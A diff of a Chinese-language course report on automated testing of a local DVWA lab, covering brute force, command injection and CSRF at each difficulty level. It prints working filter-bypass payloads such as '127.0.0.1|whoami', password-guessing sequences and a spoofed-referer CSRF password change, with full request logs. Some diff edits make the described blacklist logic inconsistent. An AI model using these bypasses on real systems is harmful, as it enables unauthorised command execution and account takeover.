@@ -151,25 +151,25 @@ Skill 显示名: dvwa-automated-testing Web Lab Solver
 http://127.0.0.1/DVWA/
 ```
 
-4. 如数据库未初始化，访问：
+1. 如数据库未初始化，访问：
 
 ```text
 http://127.0.0.1/DVWA/setup.php
 ```
 
-5. 登录 DVWA，默认实验账号通常为：
+1. 登录 DVWA，默认实验账号通常为：
 
 ```text
 admin / password
 ```
 
-6. 可选：启动 Burp Suite，确认代理监听：
+1. 可选：启动 Burp Suite，确认代理监听：
 
 ```text
 127.0.0.1:8080
 ```
 
-7. 可选：启用 Burp MCP，确认监听：
+1. 可选：启用 Burp MCP，确认监听：
 
 ```text
 127.0.0.1:9876
@@ -372,13 +372,13 @@ Course-report extraction requirements: add a compact zh-CN section named `实验
 | --- | --- | --- | --- |
 | `low` | 可利用 | `ip` 参数直接拼接到 `shell_exec('ping  ' . $target)` | `127.0.0.1 & whoami` 返回 `vin\31435` |
 | `medium` | 可利用 | 黑名单只删除 `&&` 和 `;`，遗漏单个 `&` | `127.0.0.1 && whoami` 未执行，`127.0.0.1 & whoami` 成功 |
-| `high` | 可利用 | 黑名单过滤 `&` 和带空格的 `| `，遗漏无空格管道 | `127.0.0.1 & whoami` 未执行，`127.0.0.1|whoami` 成功 |
-| `impossible` | 不可利用 | token 校验后按 `.` 拆分输入，要求四段均为数字并重组 IP | `127.0.0.1 & whoami` 和 `127.0.0.1|whoami` 均返回 `ERROR: You have entered an invalid IP.` |
+| `high` | 可利用 | 黑名单过滤 `&` 和带空格的 ` | `，遗漏无空格管道 | `127.0.0.1 & whoami` 未执行，`127.0.0.1 | whoami` 成功 |
+| `impossible` | 不可利用 | token 校验后按 `.` 拆分输入，要求四段均为数字并重组 IP | `127.0.0.1 & whoami` 和 `127.0.0.1 | whoami` 均返回 `ERROR: You have entered an invalid IP.` |
 
 实验记录：
 
 - 页面与请求模型：目标页面为 `http://127.0.0.1/dvwa/vulnerabilities/exec/`，表单使用 `POST`，核心字段为 `ip` 和 `Submit`；`impossible` 额外需要 fresh `user_token`。正常基线使用 `ip=127.0.0.1&Submit=Submit`，以 `TTL=128` 作为 ping 成功标记。
-- 源码分析：`low.php` 直接读取 `$_REQUEST['ip']` 并拼接执行系统命令。`medium.php` 使用 `str_replace()` 删除 `&&` 和 `;`，但未过滤单个 `&`。`high.php` 扩展黑名单，过滤 `&` 和 `| ` 等字符串，但未过滤无空格的 `|whoami`。`impossible.php` 检查 token，将输入按 `.` 拆为四段，要求四段均为数字，再重组 IP 执行 ping，因此命令分隔符无法进入 shell。
+- 源码分析：`low.php` 直接读取 `$_REQUEST['ip']` 并拼接执行系统命令。`medium.php` 使用 `str_replace()` 删除 `&&` 和 `;`，但未过滤单个 `&`。`high.php` 扩展黑名单，过滤 `&` 和 `|` 等字符串，但未过滤无空格的 `|whoami`。`impossible.php` 检查 token，将输入按 `.` 拆为四段，要求四段均为数字，再重组 IP 执行 ping，因此命令分隔符无法进入 shell。
 - 测试设计：测试命令只使用本机无害输出验证 `whoami`，不执行写文件、删除、持久化或外连命令。每个难度先跑正常 ping 基线，再根据源码过滤规则提交最小 proof payload；`impossible` 每次提交前刷新 token，并测试含 `&` 和 `|` 的防御探针。
 - 核心 payload/测试输入：`low` 使用 `ip=127.0.0.1 & whoami&Submit=Submit`；`medium` 先用 `ip=127.0.0.1 && whoami&Submit=Submit` 证明被过滤，再用 `ip=127.0.0.1 & whoami&Submit=Submit` 绕过；`high` 先用 `ip=127.0.0.1 & whoami&Submit=Submit` 证明被过滤，再用 `ip=127.0.0.1|whoami&Submit=Submit` 绕过；`impossible` 使用上述两个注入输入并携带 `user_token=<fresh token>` 验证被拒绝。
 - 关键证据：本次递进共发起 `31` 个 HTTP 请求，harness 执行时间为 `2026-06-02T10:25:23+08:00` 至 `2026-06-02T10:25:50+08:00`，耗时 `26.373s`。`low/medium/high` 的命令执行标记均为 `whoami` 输出 `vin\31435`；`impossible` 防御标记为 `ERROR: You have entered an invalid IP.`。请求证据位于 `dvwa-results/command-injection-progression-20260602-102141/requests/`，操作日志为 `operation-log.jsonl`。
@@ -669,7 +669,6 @@ ZAP 主动扫描摘要：
 - 增加更多靶场回归目标，例如 WebGoat、bWAPP、Mutillidae、PortSwigger Web Security Academy 本地/授权题目。
 - 增加更多可支配渗透测试工具。
 
-
 <div class="page-break"></div>
 
 # 第二部分 Brute Force 单题输出报告
@@ -712,7 +711,7 @@ ZAP 主动扫描摘要：
 ## 难度进度表
 
 | 难度 | 状态 | 表单/防护 | 请求数 | 耗时 | 关键证据 | 停止原因 |
-|---|---|---|---:|---:|---|---|
+| --- | --- | --- | ---: | ---: | --- | --- |
 | `low` | `solved_vulnerable` | GET；`username,password,Login`；无 token、无延迟、无锁定 | 8 | `0.288s` | `admin / password` 返回 `Welcome to the password protected area admin` | 已证明重复尝试可成功 |
 | `medium` | `solved_vulnerable` | GET；基础转义；失败时 `sleep(2)` | 8 | `8.398s` | 失败请求约 2s，`admin / password` 成功 | 延迟降低速度但不阻止爆破 |
 | `high` | `solved_vulnerable` | GET；每次请求需要新鲜 `user_token`；失败时 `sleep(rand(0,3))` | 13 | `7.625s` | 每次尝试前刷新 token，`admin / password` 成功 | token 防止朴素重放，但不能阻止 token-aware 自动化 |
@@ -723,7 +722,7 @@ ZAP 主动扫描摘要：
 ## 时间线
 
 | 时间 | 难度 | 工具 | 操作 | 结果 |
-|---|---|---|---|---|
+| --- | --- | --- | --- | --- |
 | `2026-06-02 09:49:57 +08:00` | 全局 | PowerShell | 记录初始时间，读取技能协议和源码列表 | 确认授权范围、模块和源码路径 |
 | `2026-06-02 09:54:03 +08:00` | setup | Python/requests | GET `login.php`，解析 `user_token` | 取得登录 token |
 | `2026-06-02 09:54:03 +08:00` | setup | Python/requests | POST `login.php` | 认证成功 |
@@ -871,7 +870,7 @@ Username and/or password incorrect.
 尝试序列：
 
 | 次序 | 输入 | 标记 | 耗时 |
-|---:|---|---|---:|
+| ---: | --- | --- | ---: |
 | 1 | `username=admin&password=dvwa2026!&Login=Login` | `failure` | `0.025s` |
 | 2 | `username=admin&password=letmein&Login=Login` | `failure` | `0.025s` |
 | 3 | `username=admin&password=123456&Login=Login` | `failure` | `0.040s` |
@@ -902,7 +901,7 @@ Username and/or password incorrect.
 尝试序列：
 
 | 次序 | 输入 | 标记 | 耗时 |
-|---:|---|---|---:|
+| ---: | --- | --- | ---: |
 | 1 | `username=admin&password=dvwa2026!&Login=Login` | `failure` | `2.055s` |
 | 2 | `username=admin&password=letmein&Login=Login` | `failure` | `2.057s` |
 | 3 | `username=admin&password=123456&Login=Login` | `failure` | `2.052s` |
@@ -933,7 +932,7 @@ Username and/or password incorrect.
 尝试序列每次都先 GET `vulnerabilities/brute/` 获取新的 `user_token`：
 
 | 次序 | 输入 | token | 标记 | 耗时 |
-|---:|---|---|---|---:|
+| ---: | --- | --- | --- | ---: |
 | 1 | `username=admin&password=dvwa2026!&Login=Login&user_token=<fresh token>` | fresh | `failure` | `3.049s` |
 | 2 | `username=admin&password=letmein&Login=Login&user_token=<fresh token>` | fresh | `failure` | `0.045s` |
 | 3 | `username=admin&password=123456&Login=Login&user_token=<fresh token>` | fresh | `failure` | `1.056s` |
@@ -1025,7 +1024,7 @@ Proof 截图：
 ## 时间与请求统计
 
 | 阶段 | 起止/耗时 | 请求数 | 说明 |
-|---|---:|---:|---|
+| --- | ---: | ---: | --- |
 | 登录与初始化 | 约 `0.11s` | 2 | GET 登录页 + POST 登录 |
 | `low` | `0.288s` | 8 | 设置难度、检查表单、基线、4 次候选 |
 | `medium` | `8.398s` | 8 | 失败请求受 `sleep(2)` 影响 |
@@ -1192,7 +1191,6 @@ py -3.11 'dvwa-results\brute-force-progression-20260602-094957\generated-harness
 - `impossible` 不建议对 `admin` 连续提交 3 次错误密码，以免触发 15 分钟锁定影响后续实验。
 - 成功判断以响应文本 `Welcome to the password protected area admin` 为准，不以 HTTP `200` 单独判断。
 
-
 <div class="page-break"></div>
 
 # 第三部分 Command Injection 单题输出报告
@@ -1229,25 +1227,25 @@ py -3.11 'dvwa-results\brute-force-progression-20260602-094957\generated-harness
 ## 难度进度
 
 | 难度 | 状态 | 漏洞/防护点 | 请求数 | 耗时 | 关键证据 | 停止原因 |
-|---|---|---|---:|---:|---|---|
+| --- | --- | --- | ---: | ---: | --- | --- |
 | `low` | `solved_vulnerable` | 直接拼接 `ip` 到 `shell_exec('ping ' . $target)` | 6 | `8.971s` | `127.0.0.1 & whoami` 返回 `vin\31435` | 已证明命令注入 |
 | `medium` | `solved_vulnerable` | 黑名单只移除 `&&` 和 `;`，漏掉单 `&` | 6 | `6.745s` | `127.0.0.1 && whoami` 被处理失败，`127.0.0.1 & whoami` 成功 | 已证明黑名单绕过 |
-| `high` | `solved_vulnerable` | 黑名单移除 `&`、`;`、`| ` 等，但漏掉无空格管道 `|` | 6 | `6.673s` | `127.0.0.1 & whoami` 被处理失败，`127.0.0.1|whoami` 成功 | 已证明黑名单绕过 |
-| `impossible` | `defended_not_vulnerable` | CSRF token + 四段数字 IP 校验，重组 IP 后执行 ping | 11 | `3.904s` | `127.0.0.1 & whoami` 和 `127.0.0.1|whoami` 均返回 `ERROR: You have entered an invalid IP.` | 防御有效，停止 |
+| `high` | `solved_vulnerable` | 黑名单移除 `&`、`;`、` | ` 等，但漏掉无空格管道 ` | ` | 6 | `6.673s` | `127.0.0.1 & whoami` 被处理失败，`127.0.0.1 | whoami` 成功 | 已证明黑名单绕过 |
+| `impossible` | `defended_not_vulnerable` | CSRF token + 四段数字 IP 校验，重组 IP 后执行 ping | 11 | `3.904s` | `127.0.0.1 & whoami` 和 `127.0.0.1 | whoami` 均返回 `ERROR: You have entered an invalid IP.` | 防御有效，停止 |
 
 总请求数：`31`，其中 `2` 个为登录初始化请求。
 
 ## 时间线
 
 | 时间 | 阶段 | 工具 | 操作 | 结果 |
-|---|---|---|---|---|
+| --- | --- | --- | --- | --- |
 | `2026-06-02 10:21:41 +08:00` | 准备 | PowerShell | 记录时间，确认 Python/Playwright 可用 | `requests`、`bs4`、Playwright 均可用 |
 | `10:23:07-10:23:25` | 截图 | Playwright helper | 捕获 `low/medium/high/impossible` 登录页、难度页、模块页 | 成功生成模块基础截图 |
 | `10:24:57` | 初次执行 | generated harness | 运行低难度测试 | 发现正则过严导致误判；响应已含 `vin\31435` |
 | `10:25:23` | setup | Python/requests | GET `login.php` 并 POST 登录 | 登录成功 |
 | `10:25:23-10:25:32` | low | Python/requests | 设置 `security=low`，检查表单，提交基线与 `& whoami` | `whoami_output=vin\31435` |
 | `10:25:32-10:25:39` | medium | Python/requests | 设置 `security=medium`，测试 `&&` 和单 `&` | 单 `&` 成功 |
-| `10:25:39-10:25:46` | high | Python/requests | 设置 `security=high`，测试 `&` 与 `|whoami` | 无空格管道成功 |
+| `10:25:39-10:25:46` | high | Python/requests | 设置 `security=high`，测试 `&` 与 ` | whoami` | 无空格管道成功 |
 | `10:25:46-10:25:50` | impossible | Python/requests | 设置 `security=impossible`，刷新 token，测试注入输入 | 均返回 invalid IP |
 | `10:26:29-10:26:43` | proof screenshots | Playwright | 提交各难度 proof payload 并截图 | 成功生成 proof 截图 |
 
@@ -1328,7 +1326,7 @@ ERROR: You have entered an invalid IP.
 - 第 8-18 行：黑名单包括 `'||'`、`'&'`、`';'`、`'| '`、`'-'`、`'$'`、`'('`、`')'`、`` ` ``
 - 第 21 行：使用 `str_replace()` 替换黑名单
 - 第 26 行：仍拼接到 `shell_exec('ping  ' . $target)`
-- 漏洞原因：过滤项是字符串黑名单，拦截了 `| ` 但没有拦截无空格管道 `|whoami`。
+- 漏洞原因：过滤项是字符串黑名单，拦截了 `|` 但没有拦截无空格管道 `|whoami`。
 
 `impossible.php`：
 
@@ -1347,7 +1345,7 @@ ERROR: You have entered an invalid IP.
 
 1. `low` 未做过滤，Windows shell 的命令连接符 `&` 可触发第二条命令。
 2. `medium` 删除 `&&` 和 `;`，应先证明 `&&` 被处理，再测试未过滤的单 `&`。
-3. `high` 删除 `&` 与带空格管道 `| `，但可能漏掉无空格管道 `|whoami`。
+3. `high` 删除 `&` 与带空格管道 `|`，但可能漏掉无空格管道 `|whoami`。
 4. `impossible` 应通过 token 和四段数字 IP 校验拒绝所有含分隔符输入。
 
 测试输入均为本机无害命令：
@@ -1551,11 +1549,11 @@ python 'dvwa-results\command-injection-progression-20260602-102141\generated-har
 ## 时间统计
 
 | 阶段 | 请求数 | 耗时 | 说明 |
-|---|---:|---:|---|
+| --- | ---: | ---: | --- |
 | 登录初始化 | 2 | 约 `0.075s` | GET 登录页 + POST 登录 |
 | `low` | 6 | `8.971s` | 正常 ping、异常输入、`& whoami` |
 | `medium` | 6 | `6.745s` | `&&` 被过滤，单 `&` 成功 |
-| `high` | 6 | `6.673s` | `&` 被过滤，`|whoami` 成功 |
+| `high` | 6 | `6.673s` | `&` 被过滤，` | whoami` 成功 |
 | `impossible` | 11 | `3.904s` | 每次提交前刷新 token，注入输入被拒绝 |
 | 总计 | 31 | `26.373s` | 不含截图和报告撰写 |
 
@@ -1567,7 +1565,7 @@ python 'dvwa-results\command-injection-progression-20260602-102141\generated-har
 
 `medium`：存在命令注入。黑名单只删除 `&&` 和 `;`，未删除单个 `&`。
 
-`high`：存在命令注入。黑名单删除 `&` 与 `| `，但没有删除无空格管道 `|`，`127.0.0.1|whoami` 可执行。
+`high`：存在命令注入。黑名单删除 `&` 与 `|`，但没有删除无空格管道 `|`，`127.0.0.1|whoami` 可执行。
 
 `impossible`：未发现可利用命令注入。服务端要求输入为四段数字 IP，并重组 IP 后执行；含命令分隔符的输入被拒绝，返回 `ERROR: You have entered an invalid IP.`。
 
@@ -1625,7 +1623,7 @@ $env:PYTHONIOENCODING='utf-8'; python 'dvwa-results\command-injection-progressio
 
 - `low`：`D:\phpStudy\PHPTutorial\WWW\DVWA\vulnerabilities\exec\source\low.php` 第 5 行直接读取 `$_REQUEST['ip']`，第 10 行直接拼接到 `shell_exec('ping  ' . $target)`。
 - `medium`：`medium.php` 第 8-11 行只过滤 `&&` 和 `;`，第 19 行仍执行拼接命令，单个 `&` 可绕过。
-- `high`：`high.php` 第 8-18 行使用黑名单，过滤 `&` 和 `| `，但未过滤无空格 `|whoami`。
+- `high`：`high.php` 第 8-18 行使用黑名单，过滤 `&` 和 `|`，但未过滤无空格 `|whoami`。
 - `impossible`：`impossible.php` 第 5 行检查 token，第 12-17 行拆分并重组四段数字 IP，第 34 行对非法输入返回 `ERROR: You have entered an invalid IP.`。
 
 ### 解题步骤
@@ -1713,10 +1711,9 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 
 - 确认 `security` Cookie 与页面底部显示的安全等级一致。
 - `impossible` 每次提交都需要 fresh `user_token`。
-- `high` 的关键绕过是 `127.0.0.1|whoami`，不要写成 `127.0.0.1 | whoami`，因为源码过滤的是带空格的 `| `。
+- `high` 的关键绕过是 `127.0.0.1|whoami`，不要写成 `127.0.0.1 | whoami`，因为源码过滤的是带空格的 `|`。
 - 成功标记以 `whoami` 输出 `vin\31435` 为准，不以 HTTP `200` 单独判断。
 - 所有命令应保持本机无害输出验证，不执行写文件、删除、外连、持久化命令。
-
 
 <div class="page-break"></div>
 
@@ -1725,6 +1722,7 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 # DVWA CSRF 自动测试报告
 
 ## 摘要
+
 - 目标: `http://127.0.0.1/dvwa/`
 - 模块: `CSRF` (`vulnerabilities/csrf/`)
 - 难度顺序: `low -> medium -> high -> impossible`
@@ -1732,6 +1730,7 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - 账号恢复: 每个难度结束后都用 `test_credentials.php` 验证 `admin/password` 可用。
 
 ## 范围与环境
+
 - 授权范围: 本地 DVWA `http://127.0.0.1/dvwa/`
 - 源码路径: `D:\phpStudy\PHPTutorial\WWW\DVWA`
 - 输出语言: `zh-CN`
@@ -1740,14 +1739,16 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - 报告目录: `D:\WorkSpace\综合实践5\dvwa-results\csrf-progression-20260602-103818`
 
 ## 难度推进
+
 | 难度 | 状态 | 关键弱点/防御 | 请求数 | 耗时 | 停止/继续原因 |
 | --- | --- | --- | ---: | ---: | --- |
-| low | vulnerable | GET password-change endpoint has no anti-CSRF token, no Referer/Origin check, and no current-password check. | 10 | 0.301s |  |
-| medium | vulnerable | Referer validation only checks whether HTTP_REFERER contains SERVER_NAME as a substring. | 11 | 0.416s |  |
+| low | vulnerable | GET password-change endpoint has no anti-CSRF token, no Referer/Origin check, and no current-password check. | 10 | 0.301s | |
+| medium | vulnerable | Referer validation only checks whether HTTP_REFERER contains SERVER_NAME as a substring. | 11 | 0.416s | |
 | high | conditionally_exploitable_same_origin_token_required | Password change does not require current password, but a fresh anti-CSRF token is required. Blind cross-site CSRF is blocked unless another same-origin issue leaks the token. | 13 | 0.545s | 常规盲跨站 CSRF 被 fresh user_token 阻止；本次继续到 impossible 用于记录课程报告要求的无解原因。 |
 | impossible | not_vulnerable | No standalone CSRF weakness observed; server requires fresh token and the current password before changing state. | 14 | 0.499s | fresh user_token + current password validation blocks CSRF. |
 
 ## 时间线
+
 - `2026-06-02T10:44:52+08:00` +0.001s [setup] harness: start -> run initialized
 - `2026-06-02T10:44:52+08:00` +0.035s [setup] Python/requests: GET login.php (get-login) -> status=200; markers=[]
 - `2026-06-02T10:44:52+08:00` +0.096s [setup] Python/requests: POST login.php (post-login) -> status=200; markers=[]
@@ -1822,7 +1823,9 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - `2026-06-02T10:50:36+08:00` +Nones [screenshots] Node Playwright: rerun authenticated screenshots after npm.cmd install playwright@1.60.0 -> returncode=0; captured 22 screenshots
 
 ## 源码分析
+
 ### low
+
 - 文件: `D:\phpStudy\PHPTutorial\WWW\DVWA\vulnerabilities\csrf\source\low.php`
 - 大小/修改时间: `1249` bytes, `2026-05-14T09:06:44+08:00`
 - `3`: `if( isset( $_GET[ 'Change' ] ) ) {`
@@ -1830,7 +1833,9 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - `6`: `$pass_conf = $_GET[ 'password_conf' ];`
 - `11`: `$pass_new = ((isset($GLOBALS["___mysqli_ston"]) && is_object($GLOBALS["___mysqli_ston"])) ? mysqli_real_escape_string($GLOBALS["___mysqli_ston"],  $pass_new ) : ((trigger_error("[MySQLConverterToo] Fix the mysql_escape_string() call! This code does not work.", E_USER_ERROR)) ? "" : ""));`
 - `20`: `$html .= "<pre>Password Changed.</pre>";`
+
 ### medium
+
 - 文件: `D:\phpStudy\PHPTutorial\WWW\DVWA\vulnerabilities\csrf\source\medium.php`
 - 大小/修改时间: `1516` bytes, `2026-05-14T09:06:44+08:00`
 - `3`: `if( isset( $_GET[ 'Change' ] ) ) {`
@@ -1839,7 +1844,9 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - `8`: `$pass_conf = $_GET[ 'password_conf' ];`
 - `13`: `$pass_new = ((isset($GLOBALS["___mysqli_ston"]) && is_object($GLOBALS["___mysqli_ston"])) ? mysqli_real_escape_string($GLOBALS["___mysqli_ston"],  $pass_new ) : ((trigger_error("[MySQLConverterToo] Fix the mysql_escape_string() call! This code does not work.", E_USER_ERROR)) ? "" : ""));`
 - `22`: `$html .= "<pre>Password Changed.</pre>";`
+
 ### high
+
 - 文件: `D:\phpStudy\PHPTutorial\WWW\DVWA\vulnerabilities\csrf\source\high.php`
 - 大小/修改时间: `2076` bytes, `2026-05-14T09:06:44+08:00`
 - `5`: `$return_message = "Request Failed";`
@@ -1856,7 +1863,9 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - `26`: `$pass_conf = $_REQUEST["password_conf"];`
 - `33`: `checkToken( $token, $_SESSION[ 'session_token' ], 'index.php' );`
 - `47`: `$return_message = "Password Changed.";`
+
 ### impossible
+
 - 文件: `D:\phpStudy\PHPTutorial\WWW\DVWA\vulnerabilities\csrf\source\impossible.php`
 - 大小/修改时间: `2177` bytes, `2026-05-14T09:06:44+08:00`
 - `3`: `if( isset( $_GET[ 'Change' ] ) ) {`
@@ -1872,6 +1881,7 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - `48`: `generateSessionToken();`
 
 ## 请求模型
+
 - 登录: `GET/POST /dvwa/login.php`; 参数 `username`, `password`, `Login`, `user_token`。
 - 设置难度: `POST /dvwa/security.php`; 参数 `security`, `seclev_submit`, `user_token`。
 - CSRF 模块: `GET /dvwa/vulnerabilities/csrf/`。
@@ -1881,35 +1891,46 @@ dvwa-results/command-injection-progression-20260602-102141/generated-harnesses/c
 - Cookie: `PHPSESSID` 保持会话，`security` 控制 DVWA 难度。
 
 ## 假设与测试设计
+
 - low: 若无 token/Referer/current-password 校验，直接 GET 应能变更密码。
 - medium: 无 Referer 和外部 Referer 应失败；包含 `127.0.0.1` 子串的 Referer 应绕过弱校验。
 - high: 缺失/错误 token 应失败；fresh token 能证明服务端仍未要求当前密码，但盲跨站 CSRF 被 token 阻止。
 - impossible: 缺失 token 或当前密码错误均失败；只有知道当前密码的合法请求能变更。
 
 ## 执行证据
+
 ### low
+
 - 表单字段: `['password_new', 'password_conf', 'Change']`; token_present=`False`
 - 基线证据: `{"markers": ["Passwords did not match."], "request": "requests/low-009-baseline-mismatch.json"}`
 - 证明请求/响应: `{"params": {"password_new": "dvwa_csrf_tmp_low_20260602", "password_conf": "dvwa_csrf_tmp_low_20260602", "Change": "Change"}, "markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "password_changed": true, "request_file": {"difficulty": "low", "label": "csrf-proof-no-token-no-referer", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=dvwa_csrf_tmp_low_20260602&password_conf=dvwa_csrf_tmp_low_20260602&Change=Change", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_new": "dvwa_csrf_tmp_low_20260602", "password_conf": "dvwa_csrf_tmp_low_20260602", "Change": "Change"}, "data": null, "json": null, "response_length": 5979, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.033}}`
 - 恢复验证: `{"response_markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "restored": true, "request_file": {"difficulty": "low", "label": "restore-password", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=password&password_conf=password&Change=Change", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive"}, "params": {"password_new": "password", "password_conf": "password", "Change": "Change"}, "data": null, "json": null, "response_length": 5979, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.031}, "credential_file": {"difficulty": "low", "label": "verify-restored-password", "method": "POST", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/test_credentials.php", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/test_credentials.php", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive", "Content-Length": "44", "Content-Type": "application/x-www-form-urlencoded"}, "params": null, "data": {"username": "admin", "password": "password", "Login": "Login"}, "json": null, "response_length": 1275, "response_markers": ["Valid password for 'admin'"], "response_snippet": "Notice : Array to string conversion in D:\\phpStudy\\PHPTutorial\\WWW\\DVWA\\dvwa\\includes\\dvwaPage.inc.php on line 79 Damn Vulnerable Web Application (DVWA)Test Credentials Test Credentials Vulnerabilities/CSRF Valid password for 'admin' Username Password", "duration_s": 0.029}}`
+
 ### medium
+
 - 表单字段: `['password_new', 'password_conf', 'Change']`; token_present=`False`
 - 基线证据: `{"no_referer_markers": ["That request didn't look correct."], "external_referer_markers": ["That request didn't look correct."]}`
 - 证明请求/响应: `{"params": {"password_new": "dvwa_csrf_tmp_medium_20260602", "password_conf": "dvwa_csrf_tmp_medium_20260602", "Change": "Change"}, "referer": "http://127.0.0.1.attacker.local/csrf.html", "markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "password_changed": true, "request_file": {"difficulty": "medium", "label": "csrf-proof-weak-referer-substring", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=dvwa_csrf_tmp_medium_20260602&password_conf=dvwa_csrf_tmp_medium_20260602&Change=Change", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive", "Referer": "http://127.0.0.1.attacker.local/csrf.html"}, "params": {"password_new": "dvwa_csrf_tmp_medium_20260602", "password_conf": "dvwa_csrf_tmp_medium_20260602", "Change": "Change"}, "data": null, "json": null, "response_length": 5988, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.047}}`
 - 恢复验证: `{"response_markers": ["Password Changed."], "credential_marker": "Valid password for 'admin'", "restored": true, "request_file": {"difficulty": "medium", "label": "restore-password", "method": "GET", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/?password_new=password&password_conf=password&Change=Change", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive", "Referer": "http://127.0.0.1.attacker.local/csrf.html"}, "params": {"password_new": "password", "password_conf": "password", "Change": "Change"}, "data": null, "json": null, "response_length": 5988, "response_markers": ["Password Changed."], "response_snippet": "Vulnerability: Cross Site Request Forgery (CSRF) :: Damn Vulnerable Web Application (DVWA) Home Instructions Setup / Reset DB Brute Force Command Injection CSRF File Inclusion File Upload Insecure CAPTCHA SQL Injection SQL Injection (Blind) Weak Session IDs XSS (DOM) XSS (Reflected) XSS (Stored) CSP Bypass JavaScript Attacks Authorisation Bypass Open HTTP Redirect Cryptography API DVWA Security PHP Info About Logout Vulnerability: Cross Site Request Forgery (CSRF) Change your admin password: Test Credentials New password: Confirm new password: Password Changed. Note: Browsers are starting to d", "duration_s": 0.049}, "credential_file": {"difficulty": "medium", "label": "verify-restored-password", "method": "POST", "url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/test_credentials.php", "final_url": "http://127.0.0.1/dvwa/vulnerabilities/csrf/test_credentials.php", "status_code": 200, "request_headers": {"User-Agent": "python-requests/2.32.3", "Accept-Encoding": "gzip, deflate", "Accept": "*/*", "Connection": "keep-alive", "Content-Length": "44", "Content-Type": "application/x-www-form-urlencoded"}, "params": null, "data": {"username": "admin", "password": "password", "Login": "Login"}, "json": null, "response_length": 1275, "response_markers": ["Valid password for 'admin'"], "response_snippet": "Notice : Array to string conversion in D:\\phpStudy\\PHPTutorial\\WWW\\DVWA\\dvwa\\includes\\dvwaPage.inc.php on line 79 Damn Vulnerable Web Application (DVWA)Test Credentials Test Credentials Vulnerabilities/CSRF Valid password for 'admin' Username Password", "duration_s": 0.044}}`
+
 ### high
+
 - 表单字段: `['password_new', 'password_conf', 'Change', 'user_token']`; token_present=`True`
 - 基线证据: `{"missing_token_markers": [], "wrong_token_markers": []}`
